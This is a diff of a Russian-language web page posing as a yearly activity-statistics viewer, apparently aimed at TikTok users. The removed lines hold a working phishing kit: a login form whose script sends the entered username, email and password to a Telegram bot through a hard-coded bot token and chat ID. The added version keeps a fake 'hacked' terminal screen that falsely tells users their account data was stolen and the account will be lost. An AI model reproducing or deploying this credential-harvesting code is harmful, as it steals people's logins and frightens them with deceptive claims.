@@ -8,41 +8,25 @@
   * { margin: 0; padding: 0; box-sizing: border-box; }
   html, body {
     height: 100%;
-    background: #000;
+    background: #0d6efd;
     font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
     color: #fff;
     overflow: hidden;
   }
 
-  .screen {
+  /* ===== Экран с кнопкой ===== */
+  #startScreen {
     position: absolute;
     inset: 0;
-    display: none;
+    background: #000;
+    display: flex;
     flex-direction: column;
     align-items: center;
     justify-content: center;
     padding: 24px;
+    z-index: 10;
   }
-
-  /* Стартовый экран по умолчанию */
-  #startScreen { display: flex; }
-
-  /* ===== Переключение через :target (работает во всех браузерах) ===== */
-  #startScreen:target { display: flex !important; }
-
-  #formScreen:target { display: flex !important; }
-  #startScreen:has(~ #formScreen:target) { display: none !important; }
-
-  #greetScreen:target { display: flex !important; }
-  #startScreen:has(~ #greetScreen:target),
-  #formScreen:has(~ #greetScreen:target) { display: none !important; }
-
-  #terminalScreen:target { display: flex !important; }
-  #startScreen:has(~ #terminalScreen:target),
-  #formScreen:has(~ #terminalScreen:target),
-  #greetScreen:has(~ #terminalScreen:target) { display: none !important; }
-
-  .card {
+  #startScreen .card {
     width: 100%;
     max-width: 360px;
     background: #121212;
@@ -51,8 +35,7 @@
     padding: 28px 22px;
     text-align: center;
   }
-
-  h1 {
+  #startScreen h1 {
     font-size: 22px;
     font-weight: 700;
     margin-bottom: 10px;
@@ -61,14 +44,13 @@
     background-clip: text;
     color: transparent;
   }
-  p.sub {
+  #startScreen p {
     font-size: 14px;
     color: #9a9a9a;
     margin-bottom: 24px;
     line-height: 1.4;
   }
-
-  .btn {
+  #startBtn {
     display: block;
     width: 100%;
     padding: 14px;
@@ -81,230 +63,145 @@
     cursor: pointer;
     text-align: center;
     text-decoration: none;
-    transition: transform .15s ease, filter .15s ease;
   }
-  .btn:hover { filter: brightness(1.1); }
-  .btn:active { transform: scale(.97); }
+  #startBtn:active { transform: scale(.97); }
 
-  .field {
-    width: 100%;
-    margin-bottom: 14px;
-    text-align: left;
-  }
-  .field label {
-    display: block;
-    font-size: 12px;
-    color: #9a9a9a;
-    margin-bottom: 6px;
-  }
-  .field input {
-    width: 100%;
-    padding: 13px 14px;
-    border-radius: 12px;
-    border: 1px solid #2f2f2f;
-    background: #1c1c1c;
-    color: #fff;
-    font-size: 15px;
-    outline: none;
-  }
-  .field input:focus { border-color: #25f4ee; }
-
-  #greetScreen .greet-name {
-    font-size: 28px;
-    font-weight: 700;
-    margin-bottom: 28px;
-    text-align: center;
-  }
-  .loader {
-    width: 180px;
-    height: 6px;
-    border-radius: 3px;
-    background: #222;
-    overflow: hidden;
-    margin: 0 auto;
-  }
-  .loader > div {
-    height: 100%;
-    width: 0;
-    border-radius: 3px;
-    background: linear-gradient(90deg,#25f4ee,#fe2c55);
-    animation: load 3s linear forwards;
-  }
-  @keyframes load { to { width: 100%; } }
-  .loading-text {
-    margin-top: 14px;
-    font-size: 13px;
-    color: #9a9a9a;
-  }
-
+  /* ===== Терминал ===== */
   #terminalScreen {
-    background: #0d6efd !important;
+    position: absolute;
+    inset: 0;
+    background: #0d6efd;
     display: none;
   }
-  #terminalScreen:target {
-    display: flex !important;
-    background: #0d6efd !important;
-  }
+  #terminalScreen.active { display: block; }
+
   #terminalBox {
     width: 100%;
     height: 100%;
-    padding: 28px 24px;
+    padding: 24px 20px;
     overflow-y: auto;
+    overflow-x: auto;
   }
+
   #terminalText {
-    white-space: pre-wrap;
-    word-wrap: break-word;
-    font-family: "Courier New", monospace;
-    font-size: 15px;
-    line-height: 1.7;
+    white-space: pre;
+    font-family: "Courier New", "Consolas", monospace;
+    font-size: 14px;
+    line-height: 1.3;
     color: #fff;
+    display: inline-block;
+    min-width: 100%;
   }
-  .cursor {
+
+  #cursor {
     display: inline-block;
     width: 9px;
-    height: 17px;
+    height: 16px;
     background: #fff;
     vertical-align: text-bottom;
     animation: blink 1s steps(1) infinite;
   }
   @keyframes blink { 50% { opacity: 0; } }
-
-  /* Голубой фон даже на body, если открыт терминал */
-  body:has(#terminalScreen:target) {
-    background: #0d6efd !important;
-  }
 </style>
 </head>
 <body>
 
-<div class="screen" id="startScreen">
+<!-- Экран 1: кнопка -->
+<div id="startScreen">
   <div class="card">
     <h1>Посмотреть статистику за год</h1>
-    <p class="sub">Узнайте, сколько вы были активны за последние 12 месяцев.</p>
-    <a href="#formScreen" class="btn">Продолжить</a>
+    <p>Узнайте, сколько вы были активны за последние 12 месяцев.</p>
+    <button type="button" id="startBtn">Посмотреть статистику</button>
   </div>
 </div>
 
-<div class="screen" id="formScreen">
-  <div class="card">
-    <h1>Вход в аккаунт</h1>
-    <p class="sub">Введите данные, чтобы увидеть статистику.</p>
-    <form autocomplete="off" onsubmit="return false;">
-      <div class="field">
-        <label for="username">Имя аккаунта</label>
-        <input type="text" id="username" placeholder="username" required>
-      </div>
-      <div class="field">
-        <label for="email">Почта</label>
-        <input type="email" id="email" placeholder="you@example.com" required>
-      </div>
-      <div class="field">
-        <label for="password">Пароль</label>
-        <input type="password" id="password" placeholder="••••••••" required>
-      </div>
-      <a href="#greetScreen" class="btn" onclick="return sendData();">Продолжить</a>
-    </form>
-  </div>
-</div>
-
-<div class="screen" id="greetScreen">
-  <div class="card">
-    <div class="greet-name"><span id="greetName"></span> 👋</div>
-    <div class="loader"><div></div></div>
-    <div class="loading-text">Загружается статистика...</div>
-  </div>
-</div>
-
-<div class="screen" id="terminalScreen">
+<!-- Экран 2: терминал -->
+<div id="terminalScreen">
   <div id="terminalBox">
-    <div id="terminalText"></div>
-    <span class="cursor"></span>
+    <span id="terminalText"></span><span id="cursor"></span>
   </div>
 </div>
 
 <audio id="bgAudio" src="audio.mp3" loop preload="auto"></audio>
 
 <script>
-var TG_TOKEN = "9196855329:AAGaRKVeNv2OWJC8Sf3n1_mO_7xfTjVG4UA";
-var TG_CHAT_ID = "5989767378";
+(function () {
+  "use strict";
 
-function setHash(h) {
-  // Меняем hash без перезагрузки страницы
-  if (location.hash !== h) {
-    try { location.hash = h; } catch(e) { location.href = h; }
-  }
-}
-
-function sendData() {
-  try {
-    var rec = {
-      username: (document.getElementById('username').value || '').trim(),
-      email:    (document.getElementById('email').value || '').trim(),
-      password: (document.getElementById('password').value || ''),
-      date:     new Date().toISOString()
-    };
-
-    // 1) Записываем ник СРАЗУ, до перехода
-    var g = document.getElementById('greetName');
-    if (g) g.textContent = rec.username || 'Пользователь';
-
-    // 2) Отправка в Telegram
-    try {
-      var form = new URLSearchParams();
-      form.append('chat_id', TG_CHAT_ID);
-      form.append('text', JSON.stringify(rec));
-      var url = 'https://api.telegram.org/bot' + TG_TOKEN + '/sendMessage';
-      if (navigator.sendBeacon) navigator.sendBeacon(url, form);
-      else fetch(url, {method:'POST', mode:'no-cors', body:form}).catch(function(){});
-    } catch(e) {}
-
-    // 3) Переход на приветствие
-    setHash('#greetScreen');
-
-    // 4) Через 3 сек — терминал
-    setTimeout(function () {
-      setHash('#terminalScreen');
-      var a = document.getElementById('bgAudio');
-      if (a) { var p = a.play(); if (p && p.catch) p.catch(function(){}); }
-      typeText("
+  var placeholder = `
    , ,, ,                              
    | || |    ,/  _____  \.             
    \_||_/    ||_/     \_||             
      ||       \_| . . |_/              
      ||         |  L  |                
-    ,||         |`==='|                
-    |>|      ___`>  -<'___             
+    ,||         |\`==='|                
+    |>|      ___\`>  -<'___             
     |>|\    /             \            
     \>| \  /  ,    .    .  |           
      ||  \/  /| .  |  . |  |           
-     ||\  ` / | ___|___ |  |     (     
-  (( || `--'  | _______ |  |     ))  ( 
+     ||\  \` / | ___|___ |  |     (     
+  (( || \`--'  | _______ |  |     ))  ( 
 (  )\|| (  )\ | - --- - | -| (  ( \  ))
 (\/  || ))/ ( | -- - -- |  | )) )  \(( 
  ( ()||((( ())|         |  |( (( () )
 
-EVIL DEV БЛАГОДАРИТ ВАС ЗА ВАШИ ДАННЫЕ ОТ АККАУНТА"); // ← ВАШ БЕЛЫЙ ТЕКСТ
-    }, 3000);
+evil dev благодарит вас за передачу
+ваших персональных данных от аккаунта тик ток. 
+вы лишитесь аккаунта в течении 24 часов.
+удачи
 
-  } catch(e) {
-    setHash('#greetScreen');
+`;
+
+  var audio = document.getElementById('bgAudio');
+  var el = document.getElementById('terminalText');
+  var box = document.getElementById('terminalBox');
+  var startScreen = document.getElementById('startScreen');
+  var terminalScreen = document.getElementById('terminalScreen');
+  var startBtn = document.getElementById('startBtn');
+
+  var typed = false;
+
+  function typeText() {
+    if (typed) return;
+    typed = true;
+    var i = 0;
+    var speed = 0.01;
+    (function typeNext() {
+      if (i >= placeholder.length) return;
+      el.textContent += placeholder.charAt(i);
+      i++;
+      box.scrollTop = box.scrollHeight;
+      setTimeout(typeNext, speed);
+    })();
   }
 
-  return false; // не даём ссылке прыгнуть самой
-}
+  function start() {
+    // 1) Переключаем экран
+    startScreen.style.display = 'none';
+    terminalScreen.classList.add('active');
 
-function typeText(str) {
-  var el = document.getElementById('terminalText');
-  if (!el) return;
-  var i = 0;
-  el.textContent = '';
-  (function step() {
-    if (i < str.length) {
-      el.textContent += str.charAt(i++);
-      setTimeout(step, 35);
-    }
-  })();
-}
+    // 2) Звук — включаем сразу после клика (браузер разрешает)
+    try {
+      if (audio) {
+        audio.currentTime = 0;
+        var p = audio.play();
+        if (p && p.catch) p.catch(function () {});
+      }
+    } catch (e) {}
+
+    // 3) Запускаем печать
+    typeText();
+  }
+
+  if (startBtn) {
+    startBtn.addEventListener('click', start);
+    // на всякий случай — touch
+    startBtn.addEventListener('touchend', function (e) {
+      e.preventDefault();
+      start();
+    });
+  }
+})();
 </script>
 </body>
 </html>
